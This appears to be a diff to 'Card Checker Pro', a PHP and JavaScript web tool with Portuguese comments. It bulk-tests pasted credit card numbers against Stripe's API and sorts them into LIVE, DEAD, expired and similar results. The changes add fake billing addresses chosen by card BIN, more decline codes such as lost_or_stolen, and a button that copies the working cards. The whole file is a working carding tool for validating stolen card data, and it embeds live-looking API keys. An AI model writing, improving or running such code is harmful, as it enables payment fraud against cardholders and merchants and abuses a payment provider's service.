@@ -3,9 +3,8 @@
 // Card Checker Pro - Stripe API Validator
 
 // CONFIGURAÇÃO
-// Substitua pela sua Publishable Key (pk_live_... ou pk_test_...)
-$api_key = 'pk_live_51Ra3gxCZyp0hMq84aMW6HqCmFQKxZDEr63sRJuBajDzFrQhLcvT2KO9AHGtv0feU85stgEZHyFYuw8vmgJvwmjZJ00ALjfgBPT';
-$delay_ms = 100; // Delay entre requisições (ms) para evitar rate limit da Stripe
+$api_key = 'pk_live_1TiySUjG2VvU27ZhnX775lWtq4Gq45tuRo3f47l3fel2t9TuG0hHT2dc9IuyITSCdm8scWA6aQ50qIPoPZ8DZuMns009QRfWOPT';
+$delay_ms = 100; // Delay entre requisições (ms)
 
 // LÓGICA DE PROCESSAMENTO (API)
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
@@ -17,12 +16,10 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         $line = trim($line);
         if (empty($line)) continue;
         
-        // Suporta formato: CC|MM|YYYY ou CC|MM|YYYY|CVV
         $parts = explode('|', $line);
         
-        // Normaliza para sempre ter 4 elementos (CVV vazio se não informado)
         if (count($parts) === 3) {
-            $parts[] = ''; // Adiciona CVV vazio
+            $parts[] = '';
         } elseif (count($parts) !== 4) {
             $results[] = ['input' => $line, 'status' => 'PARSE_ERROR', 'reason' => 'Formato inválido. Use: CC|MM|AAAA[|CVV]'];
             continue;
@@ -31,16 +28,15 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         $cc = trim($parts[0]);
         $mes = (int)trim($parts[1]);
         $ano = (int)trim($parts[2]);
-        $cvv = trim($parts[3]); // Pode ser vazio
+        $cvv = trim($parts[3]);
         
-        // 1. Validação Luhn Local (Filtro rápido de números inválidos)
+        // 1. Validação Luhn Local
         if (!luhn_check($cc)) {
             $results[] = ['input' => $line, 'status' => 'INVALID_LUHN', 'reason' => 'Falha no algoritmo de Luhn'];
             continue;
         }
         
         // 2. Validação de Data Local
-        $now = new DateTime();
         $current_month = (int)date('n');
         $current_year = (int)date('Y');
         
@@ -52,7 +48,6 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         // 3. Chamada à API Stripe
         $response = check_stripe($api_key, $cc, $mes, $ano, $cvv);
         
-        // Processa o JSON
         if ($response === false) {
             $results[] = ['input' => $line, 'status' => 'API_ERROR', 'reason' => 'Falha de conexão ou timeout'];
             continue;
@@ -60,7 +55,6 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         
         $data = json_decode($response, true);
         
-        // A Stripe retorna um objeto PaymentMethod se for válido
         $is_live = isset($data['id']) && strpos($data['id'], 'pm_') !== false;
         
         if ($is_live) {
@@ -71,12 +65,10 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
             $results[] = [
                 'input' => $line,
                 'status' => 'LIVE',
-                'reason' => "BRAND: $brand | LAST4: $last4 | FUNDING: $funding" . ($cvv ? " | CVV_OK" : " | NO_CVV"),
-                'brand' => $brand,
-                'last4' => $last4
+                'reason' => "BRAND: $brand | LAST4: $last4 | FUNDING: $funding",
+                'code' => 'SUCCESS'
             ];
         } else {
-            // Tratamento de Erros da Stripe
             $reason = 'Unknown Error';
             $code = 'UNKNOWN';
             
@@ -88,22 +80,34 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
                 $reason = $data['errors'][0]['message'] ?? 'Erro de campo';
             }
             
-            // Mapeamento de Status
             $status = 'DEAD';
-            if (strpos($code, 'expired_card') !== false) {
+            $code_lower = strtolower($code);
+
+            if (strpos($code_lower, 'expired_card') !== false) {
                 $status = 'EXPIRED';
-            } elseif (strpos($code, 'incorrect_cvc') !== false) {
+            } elseif (strpos($code_lower, 'incorrect_cvc') !== false) {
                 $status = 'WRONG_CVV';
-            } elseif (strpos($code, 'do_not_honor') !== false) {
+            } elseif (strpos($code_lower, 'do_not_honor') !== false) {
                 $status = 'DO_NOT_HONOR';
-            } elseif (strpos($code, 'insufficient_funds') !== false) {
+            } elseif (strpos($code_lower, 'insufficient_funds') !== false) {
                 $status = 'NO_FUNDS';
-            } elseif (strpos($code, 'invalid_number') !== false) {
+            } elseif (strpos($code_lower, 'invalid_number') !== false) {
                 $status = 'INVALID_NUMBER';
-            } elseif (strpos($code, 'unrecognized') !== false) {
+            } elseif (strpos($code_lower, 'unrecognized') !== false) {
                 $status = 'UNRECOGNIZED';
-            } elseif (strpos($code, 'rate_limited') !== false) {
+            } elseif (strpos($code_lower, 'rate_limited') !== false) {
                 $status = 'RATE_LIMITED';
+            } elseif (strpos($code_lower, 'lost_or_stolen') !== false) {
+                $status = 'LOST_STOLEN';
+            } elseif (strpos($code_lower, 'pickup_card') !== false) {
+                $status = 'PICKUP_CARD';
+            } elseif (strpos($code_lower, 'call_issuer') !== false) {
+                $status = 'CALL_ISSUER';
+            }
+            
+            // Se ainda for DEAD, mostra o código técnico no status
+            if ($status === 'DEAD' && $code !== 'UNKNOWN') {
+                $status = "DEAD:$code";
             }
 
             $results[] = [
@@ -114,7 +118,6 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
             ];
         }
         
-        // Throttling: Pausa breve para não sobrecarregar a API
         usleep($delay_ms * 1000); 
     }
     
@@ -125,7 +128,6 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
 
 // FUNÇÕES AUXILIARES PHP
 
-// Validação Luhn
 function luhn_check($number) {
     $number = preg_replace('/\D/', '', $number);
     $sum = 0;
@@ -144,27 +146,47 @@ function luhn_check($number) {
     return ($sum % 10 === 0);
 }
 
-// Chamada cURL para a Stripe
 function check_stripe($key, $cc, $mes, $ano, $cvv) {
     $ch = curl_init();
     $url = 'https://api.stripe.com/v1/payment_methods';
     
+    // Detecção de BIN para escolher o endereço de faturamento
+    $bin = substr($cc, 0, 2);
+    if ($bin == '55' || $bin == '43' || $bin == '50' || $bin == '51' || $bin == '52' || $bin == '53' || $bin == '54' || $bin == '56' || $bin == '57' || $bin == '58' || $bin == '59') {
+        // BINs Brasileiros Comuns (Bradesco, Itaú, Santander, etc.)
+        $address = [
+            'line1' => 'Av. Paulista, 1000',
+            'city' => 'Sao Paulo',
+            'state' => 'SP',
+            'country' => 'BR',
+            'postal_code' => '01310-100'
+        ];
+    } else {
+        // Padrão EUA
+        $address = [
+            'line1' => '123 Main St',
+            'city' => 'New York',
+            'state' => 'NY',
+            'country' => 'US',
+            'postal_code' => '10001'
+        ];
+    }
+
     $payload = [
         'type' => 'card',
         'billing_details[name]' => 'Card Checker',
         'billing_details[email]' => 'checker@example.com',
-        'billing_details[address][line1]' => '123 Main St',
-        'billing_details[address][city]' => 'New York',
-        'billing_details[address][state]' => 'NY',
-        'billing_details[address][country]' => 'US',
-        'billing_details[address][postal_code]' => '10001',
+        'billing_details[address][line1]' => $address['line1'],
+        'billing_details[address][city]' => $address['city'],
+        'billing_details[address][state]' => $address['state'],
+        'billing_details[address][country]' => $address['country'],
+        'billing_details[address][postal_code]' => $address['postal_code'],
         'card[number]' => $cc,
         'card[exp_month]' => $mes,
         'card[exp_year]' => $ano,
         'card[brand]' => 'auto'
     ];
     
-    // Adiciona CVV apenas se não estiver vazio
     if (!empty($cvv)) {
         $payload['card[cvc]'] = $cvv;
     }
@@ -208,6 +230,7 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
             --warn: #ffab00;
             --err: #ff5252;
         }
+        * { box-sizing: border-box; }
         body {
             font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
             background-color: var(--bg);
@@ -217,7 +240,6 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
             display: flex;
             flex-direction: column;
             height: 100vh;
-            box-sizing: border-box;
         }
         .header {
             display: flex;
@@ -226,6 +248,7 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
             margin-bottom: 20px;
             border-bottom: 1px solid #444;
             padding-bottom: 10px;
+            flex-shrink: 0;
         }
         .stats {
             display: flex;
@@ -247,7 +270,7 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
             grid-template-columns: 1fr 1fr;
             gap: 20px;
             flex: 1;
-            overflow: hidden;
+            min-height: 0; /* Importante para o overflow funcionar em grid */
         }
         .pane {
             display: flex;
@@ -256,6 +279,7 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
             border: 1px solid #333;
             border-radius: 8px;
             padding: 10px;
+            min-height: 0; /* Importante para o overflow funcionar em grid */
         }
         .pane-header {
             font-size: 1.1em;
@@ -263,6 +287,8 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
             color: #fff;
             display: flex;
             justify-content: space-between;
+            align-items: center;
+            flex-shrink: 0;
         }
         textarea {
             flex: 1;
@@ -274,34 +300,44 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
             resize: none;
             border-radius: 4px;
             font-size: 12px;
+            min-height: 0;
         }
         .controls {
             margin-top: 10px;
             display: flex;
             gap: 10px;
+            flex-shrink: 0;
         }
         button {
             background: var(--accent);
             color: white;
             border: none;
-            padding: 10px 20px;
+            padding: 8px 15px;
             border-radius: 4px;
             cursor: pointer;
             font-weight: bold;
             transition: background 0.2s;
+            font-size: 0.9em;
         }
         button:hover { background: #0056b3; }
         button:disabled { background: #555; cursor: not-allowed; }
         
+        #results-container {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            min-height: 0;
+        }
         #results {
             flex: 1;
-            overflow-y: auto;
+            overflow-y: auto; /* Scroll interno garantido */
             background: #111;
             border: 1px solid #333;
             border-radius: 4px;
             padding: 10px;
             font-family: monospace;
-            font-size: 13px;
+            font-size: 12px;
+            min-height: 0;
         }
         .result-row {
             padding: 4px 0;
@@ -315,10 +351,11 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
             border-radius: 3px;
             font-size: 0.8em;
             font-weight: bold;
-            min-width: 100px;
+            min-width: 110px;
             text-align: center;
             flex-shrink: 0;
             margin-left: 10px;
+            word-break: break-all;
         }
         .bg-live { background: rgba(0, 200, 83, 0.2); color: var(--live); border: 1px solid var(--live); }
         .bg-dead { background: rgba(213, 0, 0, 0.2); color: var(--dead); border: 1px solid var(--dead); }
@@ -356,12 +393,11 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
     <div class="pane">
         <div class="pane-header">
             <span>Input List (CVV Opcional)</span>
-            <button onclick="clearInput()" style="padding: 5px 10px; font-size: 0.8em; background: #555;">Limpar</button>
+            <button onclick="clearInput()" style="background: #555;">Limpar</button>
         </div>
         <textarea id="input-area" placeholder="Cole seus cartões aqui...&#10;Formato: 4242424242424242|12|2030 ou 4242424242424242|12|2030|123"></textarea>
         <div class="controls">
             <button id="btn-start" onclick="startCheck()">▶ Start Check</button>
-            <button id="btn-copy-live" onclick="copyLive()" style="background: var(--live);">Copiar LIVEs</button>
         </div>
     </div>
 
@@ -369,10 +405,15 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
     <div class="pane">
         <div class="pane-header">
             <span>Resultados</span>
-            <span id="status-indicator"></span>
+            <div style="display: flex; gap: 5px;">
+                <button onclick="copyLive()" style="background: var(--live);">Copiar LIVEs</button>
+                <span id="status-indicator" style="font-size: 0.9em; align-self: center;"></span>
+            </div>
         </div>
-        <div id="results">
-            <div style="color:#666;">Aguardando input... Cole seus cartões no painel à esquerda e clique em Start.</div>
+        <div id="results-container">
+            <div id="results">
+                <div style="color:#666;">Aguardando input... Cole seus cartões no painel à esquerda e clique em Start.</div>
+            </div>
         </div>
     </div>
 </div>
@@ -405,18 +446,15 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
         const statusIndicator = document.getElementById('status-indicator');
         const resultsDiv = document.getElementById('results');
 
-        // Limpa resultados anteriores e prepara UI
         resultsDiv.innerHTML = '<div style="text-align:center; padding: 20px;"><span class="spinner"></span> Processando... Aguarde.</div>';
         btnStart.disabled = true;
         statusIndicator.innerHTML = '';
         liveCards = [];
 
-        // Contagem inicial de linhas para o total
         const totalLines = input.split('\n').filter(l => l.trim()).length;
         updateStats(totalLines, 0, 0, 0);
 
         try {
-            // Envia o POST para o mesmo arquivo
             const formData = new FormData();
             formData.append('cards', input);
 
@@ -434,7 +472,6 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
 
             const data = await response.json();
 
-            // Renderiza os resultados
             let html = '';
             let countLive = 0;
             let countDead = 0;
@@ -457,10 +494,9 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
                     countDead++;
                 } else {
                     badgeClass = 'bg-error';
-                    countDead++; // Conta erros como não-live
+                    countDead++;
                 }
 
-                // Formata a linha de resultado
                 const safeInput = item.input.replace(/</g, '&lt;').replace(/>/g, '&gt;');
                 const safeReason = item.reason.replace(/</g, '&lt;').replace(/>/g, '&gt;');
                 
@@ -476,9 +512,9 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
             updateStats(total, countLive, countDead, countExp);
             
             if (countLive === 0) {
-                statusIndicator.innerHTML = '<span style="color:var(--dead);">Nenhum LIVE encontrado.</span>';
+                statusIndicator.innerHTML = '<span style="color:var(--dead);">Nenhum LIVE.</span>';
             } else {
-                statusIndicator.innerHTML = `<span style="color:var(--live);">${countLive} LIVE(s) encontrado(s).</span>`;
+                statusIndicator.innerHTML = `<span style="color:var(--live);">${countLive} LIVEs.</span>`;
             }
 
         } catch (err) {
@@ -499,7 +535,6 @@ function check_stripe($key, $cc, $mes, $ano, $cvv) {
             alert(`${liveCards.length} cartões LIVE copiados para a área de transferência!`);
         }).catch(err => {
             console.error('Falha ao copiar: ', err);
-            // Fallback para navegadores antigos
             const textArea = document.createElement("textarea");
             textArea.value = textToCopy;
             document.body.appendChild(textArea);
